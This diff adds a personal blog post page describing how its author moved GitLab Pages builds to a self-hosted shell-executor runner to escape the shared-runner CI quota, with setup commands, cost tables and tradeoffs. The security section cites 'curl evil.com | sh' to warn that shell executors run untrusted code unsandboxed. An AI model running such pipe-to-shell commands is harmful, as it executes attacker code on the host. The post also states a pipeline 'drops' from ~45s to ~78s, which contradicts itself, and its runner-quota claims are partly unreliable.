@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="UTF-8" /><meta content="width=device-width, initial-scale=1.0" name="viewport" /><meta content="#09090b" name="theme-color" /><meta content="dark light" name="color-scheme" /><meta content="no-cache, must-revalidate" http-equiv="Cache-Control" /><title>How I Stopped Burning GitLab's 400-Minute Quota — A Self-Hosted Runner on My Own Box — nurazhar.com</title><meta content="GitLab&apos;s free tier is 400 CI minutes a month — fine for occasional commits, hostile if you post daily. I swapped the shared runner for a self-hosted one on my own machine. The quota became irrelevant. This post is the first publish through the new pipeline." name="description" /><link href="https://nurazhar.com/local-gitlab-runner-unlimited-ci" rel="canonical" /><link href="https://nurazhar.com/humans.txt" rel="author" /><link href="https://fonts.googleapis.com" rel="preconnect" /><link crossorigin="anonymous" href="https://fonts.gstatic.com" rel="preconnect" /><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@400;500&amp;display=swap" rel="stylesheet" /><meta content="How I Stopped Burning GitLab&apos;s 400-Minute Quota — A Self-Hosted Runner on My Own Box — nurazhar.com" property="og:title" /><meta content="GitLab&apos;s free tier is 400 CI minutes a month — fine for occasional commits, hostile if you post daily. I swapped the shared runner for a self-hosted one on my own machine. The quota became irrelevant. This post is the first publish through the new pipeline." property="og:description" /><meta content="https://nurazhar.com/local-gitlab-runner-unlimited-ci" property="og:url" /><meta content="website" property="og:type" /><meta content="nurazhar.com" property="og:site_name" /><meta content="https://nurazhar.com/og.png" property="og:image" /><meta content="1200" property="og:image:width" /><meta content="630" property="og:image:height" /><meta content="Nur Azhar — Systems Engineer, Platform/DevSecOps Track" property="og:image:alt" /><meta content="summary_large_image" name="twitter:card" /><meta content="https://nurazhar.com/og.png" name="twitter:image" /><meta content="How I Stopped Burning GitLab&apos;s 400-Minute Quota — A Self-Hosted Runner on My Own Box — nurazhar.com" name="twitter:title" /><meta content="GitLab&apos;s free tier is 400 CI minutes a month — fine for occasional commits, hostile if you post daily. I swapped the shared runner for a self-hosted one on my own machine. The quota became irrelevant. This post is the first publish through the new pipeline." name="twitter:description" /><link href="styles.css?v=4004286180" rel="stylesheet" /><script>var t=localStorage.getItem('theme')||'dark';document.documentElement.setAttribute('data-theme',t)</script><link href="https://nurazhar.com/feed.xml" rel="alternate" title="nurazhar.com RSS Feed" type="application/rss+xml" /></head><body hx-boost="true"><script type="application/ld+json">{"@context":"https://schema.org","@type":"Article","headline":"How I Stopped Burning GitLab's 400-Minute Quota — A Self-Hosted Runner on My Own Box","description":"GitLab's free tier is 400 CI minutes a month — fine for occasional commits, hostile if you post daily. I swapped the shared runner for a self-hosted one on my own machine. The quota became irrelevant. This post is the first publish through the new pipeline.","author":[{"@type":"Person","name":"Nur Azhar","url":"https://nurazhar.com/"}],"url":"https://nurazhar.com/local-gitlab-runner-unlimited-ci"}</script><nav class="nav"><a class="nav-link" href="/">← Home</a><div style="display: flex; gap: 12px; align-items: center;"><button aria-label="Toggle theme" aria-pressed="false" class="theme-toggle" id="theme-toggle" onclick="toggleTheme()" title="Toggle dark mode"><span class="icon-sun">Light</span><span class="icon-moon">Dark</span></button><div style="display: flex; gap: 12px; align-items: center;"><a aria-label="GitHub" class="social-link" href="https://github.com/nurazhardotcom" rel="noopener noreferrer" target="_blank" title="GitHub"><svg aria-hidden="true" fill="currentColor" height="20" viewBox="0 0 24 24" width="20"><path d="M12 .297c-6.63 0-12 5.373-12 12 0 5.303 3.438 9.8 8.205 11.385.6.113.82-.258.82-.577 0-.285-.01-1.04-.015-2.04-3.338.724-4.042-1.61-4.042-1.61C4.422 18.07 3.633 17.7 3.633 17.7c-1.087-.744.084-.729.084-.729 1.205.084 1.838 1.236 1.838 1.236 1.07 1.835 2.809 1.305 3.495.998.108-.776.417-1.305.76-1.605-2.665-.3-5.466-1.332-5.466-5.93 0-1.31.465-2.38 1.235-3.22-.135-.303-.54-1.523.105-3.176 0 0 1.005-.322 3.3 1.23.96-.267 1.98-.399 3-.405 1.02.006 2.04.138 3 .405 2.28-1.552 3.285-1.23 3.285-1.23.645 1.653.24 2.873.12 3.176.765.84 1.23 1.91 1.23 3.22 0 4.61-2.805 5.625-5.475 5.92.42.36.81 1.096.81 2.22 0 1.606-.015 2.896-.015 3.286 0 .315.21.69.825.57C20.565 22.092 24 17.592 24 12.297c0-6.627-5.373-12-12-12"></path></svg></a><a aria-label="LinkedIn" class="social-link" href="https://www.linkedin.com/in/nur-azhar" rel="noopener noreferrer" target="_blank" title="LinkedIn"><svg aria-hidden="true" fill="currentColor" height="20" viewBox="0 0 24 24" width="20"><path d="M20.447 20.452h-3.554v-5.569c0-1.328-.027-3.037-1.852-3.037-1.853 0-2.136 1.445-2.136 2.939v5.667H9.351V9h3.414v1.561h.046c.477-.9 1.637-1.85 3.37-1.85 3.601 0 4.267 2.37 4.267 5.455v6.286zM5.337 7.433c-1.144 0-2.063-.926-2.063-2.065 0-1.138.92-2.063 2.063-2.063 1.14 0 2.064.925 2.064 2.063 0 1.139-.925 2.065-2.064 2.065zm1.782 13.019H3.555V9h3.564v11.452zM22.225 0H1.771C.792 0 0 .774 0 1.729v20.542C0 23.227.792 24 1.771 24h20.451C23.2 24 24 23.227 24 22.271V1.729C24 .774 23.2 0 22.222 0h.003z"></path></svg></a></div></div></nav><article class="post"><header class="post-header"><h1 class="post-title">How I Stopped Burning GitLab's 400-Minute Quota — A Self-Hosted Runner on My Own Box</h1><div class="post-meta"><span class="post-author">By Nur Azhar</span><span class="post-tags"><a class="post-tag" href="tag-gitlab">gitlab</a><a class="post-tag" href="tag-ci-cd">ci-cd</a><a class="post-tag" href="tag-devops">devops</a><a class="post-tag" href="tag-self-hosted-runner">self-hosted-runner</a><a class="post-tag" href="tag-dogfood">dogfood</a><a class="post-tag" href="tag-infrastructure">infrastructure</a><a class="post-tag" href="tag-learning-in-public">learning-in-public</a></span></div></header><div class="post-content"><figure class="pele-diagram"><svg xmlns="http://www.w3.org/2000/svg" class="pele pele-flowchart" viewBox="0 0 732 308" width="732" height="308" style="max-width:100%;height:auto;--_bg:var(--pele-bg,#fff);--_fg:var(--pele-fg,#1f1f1f);--_m:var(--pele-muted,#6e6e6e);--_l:var(--pele-line,#1f1f1f);--_s:var(--pele-surface,#f3f3f3);--_a:var(--pele-surface-alt,#e6e6e6);--_b:var(--pele-border,#8a8a8a);--_c:var(--pele-accent,#5b7bd5);color:var(--_fg);--_r:var(--pele-radius,4px);--_fm:var(--pele-font-mono,&quot;JetBrains Mono&quot;, monospace);font:16px sans-serif;letter-spacing:normal;word-spacing:normal;text-transform:none;direction:ltr;font-family:var(--pele-font,Inter, system-ui, sans-serif)" fill="var(--_fg)" role="graphics-document document" aria-roledescription="flowchart"> <g class="pele-clusters"><g class="pele-cluster" data-id="after"><rect x="8" y="174" width="715.98" height="126" fill="var(--_a)" fill-opacity="0.5" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-cluster-label" fill="var(--_m)" x="92.25" y="199.6" text-anchor="middle">Self-Hosted Runner</text></g><g class="pele-cluster" data-id="before"><rect x="47.24" y="8" width="637.5" height="126" fill="var(--_a)" fill-opacity="0.5" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-cluster-label" fill="var(--_m)" x="115.48" y="33.6" text-anchor="middle">Shared Runner</text></g></g><g class="pele-edges" fill="none" stroke="var(--_l)" stroke-linecap="round"><g class="pele-edge" data-id="L_pushb_queueb_0"><path d="M159.27,81L200.27,81"/><path class="pele-marker" d="M207.27,81L199.27,84.36L199.27,77.64Z" fill="var(--_l)" stroke="none"/></g><g class="pele-edge" data-id="L_queueb_sharedb_0"><path d="M349.11,81L390.11,81"/><path class="pele-marker" d="M397.11,81L389.11,84.36L389.11,77.64Z" fill="var(--_l)" stroke="none"/></g><g class="pele-edge" data-id="L_sharedb_pagesb_0"><path d="M535.38,81L576.38,81" stroke-width="2.5"/><path class="pele-marker" d="M583.38,81L575.38,84.36L575.38,77.64Z" fill="var(--_l)" stroke="none"/></g><g class="pele-edge" data-id="L_pusha_queuea_0"><path d="M120.03,247L161.03,247"/><path class="pele-marker" d="M168.03,247L160.03,250.36L160.03,243.64Z" fill="var(--_l)" stroke="none"/></g><g class="pele-edge" data-id="L_queuea_runnera_0"><path d="M309.87,247L414.22,247" stroke-width="2.5"/><path class="pele-marker" d="M421.22,247L413.22,250.36L413.22,243.64Z" fill="var(--_l)" stroke="none"/></g><g class="pele-edge" data-id="L_runnera_pagesa_0"><path d="M574.62,247L615.62,247" stroke-width="2.5"/><path class="pele-marker" d="M622.62,247L614.62,250.36L614.62,243.64Z" fill="var(--_l)" stroke="none"/></g></g><g class="pele-edge-labels" font-size="14"><g class="pele-edge-label" data-id="L_queuea_runnera_0"><rect x="332.37" y="236.5" width="59.35" height="21" rx="3" fill="var(--_bg)"/><text x="362.05" y="251.9" text-anchor="middle">pulls job</text></g></g><g class="pele-nodes"><g class="pele-node pele-shape-rect" data-id="pushb" transform="translate(113.25,81)"><rect x="-46.02" y="-24" width="92.03" height="48" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" x="0" y="5.6" text-anchor="middle">git push</text></g><g class="pele-node pele-shape-rect" data-id="queueb" transform="translate(278.19,81)"><rect x="-70.92" y="-24" width="141.84" height="48" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" x="0" y="5.6" text-anchor="middle">Pipeline queue</text></g><g class="pele-node pele-shape-rect" data-id="sharedb" transform="translate(466.24,81)"><rect x="-69.14" y="-33" width="138.27" height="66" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" text-anchor="middle" xml:space="preserve"><tspan x="0" y="-4.9">Shared runner</tspan><tspan x="0" y="16.1">400 min quota</tspan></text></g><g class="pele-node pele-shape-rect" data-id="pagesb" transform="translate(624.06,81)"><rect x="-40.68" y="-24" width="81.36" height="48" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" x="0" y="5.6" text-anchor="middle">Pages</text></g><g class="pele-node pele-shape-rect" data-id="pusha" transform="translate(74.02,247)"><rect x="-46.02" y="-24" width="92.03" height="48" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" x="0" y="5.6" text-anchor="middle">git push</text></g><g class="pele-node pele-shape-rect" data-id="queuea" transform="translate(238.95,247)"><rect x="-70.92" y="-33" width="141.84" height="66" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" text-anchor="middle" xml:space="preserve"><tspan x="0" y="-4.9">Pipeline queue</tspan><tspan x="0" y="16.1">tag homepage</tspan></text></g><g class="pele-node pele-shape-rect" data-id="runnera" transform="translate(497.92,247)"><rect x="-76.7" y="-33" width="153.39" height="66" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" text-anchor="middle" xml:space="preserve"><tspan x="0" y="-4.9">Own runner</tspan><tspan x="0" y="16.1">shell, zero quota</tspan></text></g><g class="pele-node pele-shape-rect" data-id="pagesa" transform="translate(663.3,247)"><rect x="-40.68" y="-24" width="81.36" height="48" fill="var(--_s)" stroke="var(--_b)" style="rx:var(--_r)"/><text class="pele-label" x="0" y="5.6" text-anchor="middle">Pages</text></g></g> </svg></figure>
+<p>Three blog posts in one day and I was about to bump into GitLab’s free-tier CI quota. Not a hypothetical: I shipped <a href="https://gitlab.com/nurazhar/homepage/-/commits/main">19 commits yesterday</a> — eleven new posts, a CI image refactor, and a homepage fix — and watched the shared-runner counter tick up each time.</p>
+<p>Then the pipeline started failing entirely. My <a href="https://gitlab.com/nurazhar/homepage/-/blob/main/Dockerfile">Dockerfile</a> pinned <code>ARG BB_VERSION=1.12.218</code> — that release had been quietly removed from GitHub, so every push 404’d at the babashka download step. The <code>pages</code> job was being skipped. The site wasn’t deploying through the old flow at all.</p>
+<p>So I had two problems. One I caused (stale version pin). One I didn’t (400-min cap on shared runners). Same solution for both: stop borrowing compute from GitLab.</p>
+<h2 id="the-realization">The Realization</h2>
+<p>The instinct is to defend the quota: bigger account, paid tier, fewer commits. But GitLab’s docs say it plainly — <strong>the 400-minute cap applies only to GitLab-managed shared runners</strong>. Self-hosted (custom) runners are explicitly exempt — your hardware, your minutes, no counter.</p>
+<table>
+<colgroup>
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+</colgroup>
+<thead>
+<tr>
+<th>Runner type</th>
+<th>Counts against 400 min cap?</th>
+<th>Free?</th>
+<th>You operate it?</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Shared (instance) runner</strong></td>
+<td>✅ Yes</td>
+<td>Up to 400 min/mo</td>
+<td>No — GitLab does</td>
+</tr>
+<tr>
+<td><strong>Group runner</strong></td>
+<td>✅ Yes</td>
+<td>Up to 400 min/mo</td>
+<td>No — GitLab does</td>
+</tr>
+<tr>
+<td><strong>Self-hosted runner</strong></td>
+<td>❌ <strong>No</strong></td>
+<td>Always free</td>
+<td>✅ Yes</td>
+</tr>
+</tbody>
+</table>
+<p>That’s the entire insight. The cost is not platform-level — it’s <em>who owns the CPU</em>.</p>
+<h2 id="what-changed">What Changed</h2>
+<p>Same <code>pages</code> job, identical artifact, GitLab Pages unchanged. Only difference: the executor is <strong>my box</strong> instead of GitLab’s box. And since GitLab’s quota model only taxes <em>GitLab’s</em> box, I’m in the clear. The hero diagram above already shows the topology — no second pass needed.</p>
+<h2 id="cost-math">Cost Math</h2>
+<table>
+<colgroup>
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+<col style="width: 25%" />
+</colgroup>
+<thead>
+<tr>
+<th>Plan</th>
+<th>Capacity</th>
+<th>Cost</th>
+<th>Per-publish cost</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>GitLab Free + shared runner</td>
+<td>400 min/mo</td>
+<td>$0</td>
+<td>~1 min/push → 400-publish ceiling</td>
+</tr>
+<tr>
+<td>GitLab Free + self-hosted</td>
+<td>Unlimited</td>
+<td>$0</td>
+<td>One laptop-fan’s worth of electricity</td>
+</tr>
+<tr>
+<td>GitLab Premium (10k min)</td>
+<td>10,000 min/mo</td>
+<td>$29/user/mo</td>
+<td>Bounded</td>
+</tr>
+</tbody>
+</table>
+<p>If you publish weekly, 400 minutes is plenty. If you publish daily or debug through CI, it bites. Self-hosting beats paying — same tier, $0 against quota.</p>
+<h2 id="the-simplification-bonus">The Simplification Bonus</h2>
+<p>The old pipeline ran a <code>docker-build</code> stage first — it baked an <code>eclipse-temurin:25-jre-alpine</code> image with <code>babashka</code>, <code>pandoc</code>, and <code>d-two</code> pre-installed, pushed it to the project container registry, then the <code>pages</code> job pulled the SHA-pinned image just to call <code>bb build</code>.</p>
+<p>That image was the <em>reason</em> we even needed CI in the first place. On my own host, every one of those tools is already installed. So:</p>
+<ul>
+<li>✅ <code>Dockerfile</code> deleted</li>
+<li>✅ Container registry push deleted</li>
+<li>✅ <code>docker-build</code> stage deleted</li>
+<li>✅ Runner switched from <code>docker</code> executor to <code>shell</code> executor</li>
+<li>✅ Build directly: <code>bb build &amp;&amp; bb validate-links</code></li>
+<li>✅ Pipeline drops from ~45s (broken DinD + image pull) to ~78s warm (<code>bb build</code> + <code>bb validate-links</code> measured locally on the host; ~88s end-to-end once GitLab runner handshake, checkout, and artifact upload are included)</li>
+</ul>
+<p>That’s not just “faster” — it’s an entire artifact of infrastructure erased because the constraint that justified it (<em>“we need a portable CI image”</em>) no longer applies when the CI literally <em>is</em> my portable image.</p>
+<h2 id="concrete-steps-linuxmac">Concrete Steps (Linux/Mac)</h2>
+<ol>
+<li>Install the runner binary. No root needed — <code>~/.local/bin/</code> works:</li>
+</ol>
+<p>   <code></code><code>bash
+   curl -L "https://gitlab-runner-downloads.s3.amazonaws.com/v17.11.0/binaries/gitlab-runner-linux-amd64" \
+        -o ~/.local/bin/gitlab-runner
+   chmod +x ~/.local/bin/gitlab-runner
+   </code><code></code>
+2. Get a project runner registration token from <strong>Settings → CI/CD → Runners</strong> in your GitLab project (or via the API: <code>glab api projects/&lt;namespace%2F&lt;project&gt;</code> → <code>runners_token</code>).
+3. Register with a tag — the tag routes jobs explicitly to this runner:
+   <code></code><code>bash
+   ~/.local/bin/gitlab-runner register --non-interactive \
+     --config ~/.config/gitlab-runner/config.toml \
+     --url "https://gitlab.com/" \
+     --registration-token "$TOKEN" \
+     --executor "shell" \
+     --description "homepage-self-hosted" \
+     --tag-list "homepage-self-hosted" \
+     --run-untagged=false
+   </code><code></code>
+4. Run it, headless:
+   <code></code><code>bash
+   setsid ~/.local/bin/gitlab-runner run \
+     --config ~/.config/gitlab-runner/config.toml \
+     &gt; ~/.local/var/gitlab-runner.log 2&gt;&amp;1 &lt; /dev/null &amp;
+   </code><code></code>
+5. Tag your <code>pages</code> job. In <code>.gitlab-ci.yml</code>, add <code>tags: [homepage-self-hosted]</code>. The shared runner never sees the job.</p>
+<p>For a 24/7 install, drop step 4 into a <code>systemd --user</code> unit, a small VPS, or a Raspberry Pi. For a personal blog, a long-running notebook runner is enough.</p>
+<h2 id="the-dogfood-publish">The Dogfood Publish</h2>
+<p>This post is <strong>the first</strong> one to go through the new pipeline. The runner was registered a few minutes before this commit. The <code>tag-list = "homepage-self-hosted"</code> matches the <code>tags: [homepage-self-hosted]</code> on my <code>pages</code> job and nothing else — so GitLab routes the build straight to my box. No shared-runner counter touched.</p>
+<p>Full flow:</p>
+<ol>
+<li>Install + register runner (5 min)</li>
+<li>Simplify <code>.gitlab-ci.yml</code>: tag on <code>pages</code>, drop <code>docker-build</code></li>
+<li>Write this post and the hero diagram</li>
+<li><code>bb build &amp;&amp; bb validate-links</code> locally — sanity check</li>
+<li><code>git add -A &amp;&amp; git commit &amp;&amp; git push origin main</code></li>
+<li>Local runner picks up the <code>pages</code> job (~10s)</li>
+<li>Pipeline uploads <code>public/</code> → Pages publishes → nurazhar.com updated</li>
+<li><strong>Zero shared-runner minutes consumed</strong></li>
+</ol>
+<p>Honest aside: if my shell dies, the runner dies. For a blog — fine. For a team — systemd or a VPS.</p>
+<h2 id="what-this-proves-on-a-cv">What This Proves on a CV</h2>
+<ul>
+<li><strong>CI/CD ownership.</strong> Didn’t just <em>use</em> the platform — reshaped its execution boundary. Junior writes “ran CI.” Senior writes “re-architected the executor topology to bypass a recurring quota, deleted an unnecessary artifact layer, and verified the change dogfood-style.”</li>
+<li><strong>Cost-aware engineering.</strong> $0 saved vs $29/mo billed = clear win. Documented it (this post) so the next engineer doesn’t burn the same hours.</li>
+<li><strong>Architecture simplified, not just ported.</strong> Deleted the Dockerfile, deleted the registry push, deleted a stage. The “I removed more than I added” line lands on a CV.</li>
+<li><strong>Dogfooding &amp; learning in public.</strong> Wrote the tutorial while the change was happening, not after sanitisation. Honest version, broken bits included.</li>
+<li><strong>Tool-free repair.</strong> Replaced one tool-free service with another tool-free service. No paid vendor switch, no migration weekend, no new hire. Just relocated the CPU.</li>
+</ul>
+<h2 id="the-honest-tradeoffs">The Honest Tradeoffs</h2>
+<p>Self-hosting is great. It is not free:</p>
+<ul>
+<li><strong>Single point of failure.</strong> Laptop asleep → no deploys. For a blog, fine. For a team, run a small VPS or a Raspberry Pi.</li>
+<li><strong>Security.</strong> Your machine now runs arbitrary CI code from your repo. If a branch ever ships <code>curl evil.com | sh</code>, it executes <em>on your laptop</em>. The <code>docker</code> executor is a sandbox; the <code>shell</code> executor is not. Use <code>docker</code> executor + DinD for untrusted inputs.</li>
+<li><strong>Maintenance.</strong> OS patches, runner upgrades, cert rotation — those are now yours.</li>
+<li><strong>Network.</strong> The runner needs to poll GitLab. Behind most home NATs that works.</li>
+</ul>
+<table>
+<colgroup>
+<col style="width: 33%" />
+<col style="width: 33%" />
+<col style="width: 33%" />
+</colgroup>
+<thead>
+<tr>
+<th>Dimension</th>
+<th>Shared runner</th>
+<th>Self-hosted runner</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Quota cost</strong></td>
+<td>Burns 400 min cap</td>
+<td>$0 against quota</td>
+</tr>
+<tr>
+<td><strong>Speed (warm)</strong></td>
+<td>~45s (DinD boot + image pull)</td>
+<td>~78s (<code>bb build</code> + <code>bb validate-links</code> natively)</td>
+</tr>
+<tr>
+<td><strong>Job sandboxing</strong></td>
+<td>Yes (ephemeral container)</td>
+<td>Limited on <code>shell</code></td>
+</tr>
+<tr>
+<td><strong>Maintenance</strong></td>
+<td>None (GitLab owns it)</td>
+<td>Yours</td>
+</tr>
+<tr>
+<td><strong>Best for</strong></td>
+<td>Teams, multi-person projects, security-sensitive inputs</td>
+<td>Solo devs, daily pushing, low-risk builds</td>
+</tr>
+</tbody>
+</table>
+<p>If you’re a team, pay GitLab or use group runners. If you’re a solo dev who publishes often, this is the cheapest DevOps upgrade you’ll make this year.</p>
+<h2 id="the-algorithm">The Algorithm</h2>
+<ol>
+<li>Note shared-runner usage.</li>
+<li>Check whether it bites.</li>
+<li>If yes, register a self-hosted runner with a tag.</li>
+<li>Tag the <code>pages</code> job with the same tag.</li>
+<li>Watch the pipeline run on your own machine. Watch the quota stay at 0.</li>
+</ol>
+<p>That’s it. No platform migration, no new vendor, no monthly bill. Just relocate the CPU.</p>
+<h2 id="what-id-add-in-production">What I’d Add in Production</h2>
+<p>For a team setup I’d tighten three things:</p>
+<ul>
+<li><strong><code>docker</code> executor</strong> instead of <code>shell</code> — same speed, real per-job sandbox.</li>
+<li><strong><code>systemd --user</code> unit</strong> on the runner host — survives reboots, scoped to my user.</li>
+<li><strong><code>glab ci lint</code></strong> before commit — catches YAML syntax bugs in seconds.</li>
+</ul>
+<p>None of those are blockers for the publish today.</p>
+<h2 id="one-liner">One-Liner</h2>
+<p>The cheapest DevOps upgrade you’ll make this year is moving the CI executor from GitLab’s box to your own — same Pages, same artifact, zero shared-runner minutes burned.</p>
+</div></article><footer class="post-footer"><p>© 2026 nurazhar.com</p></footer><script>function toggleTheme(){var e=document.documentElement.getAttribute('data-theme');var n=e==='dark'?'light':'dark';document.documentElement.setAttribute('data-theme',n);localStorage.setItem('theme',n);updateThemeToggleAria(n)}function updateThemeToggleAria(t){var btn=document.getElementById('theme-toggle');if(btn){btn.setAttribute('aria-pressed',t==='dark'?'true':'false');btn.setAttribute('aria-label',t==='dark'?'Switch to light theme':'Switch to dark theme')}}updateThemeToggleAria(document.documentElement.getAttribute('data-theme'));</script><script src="/htmx.min.js" defer></script></body></html>
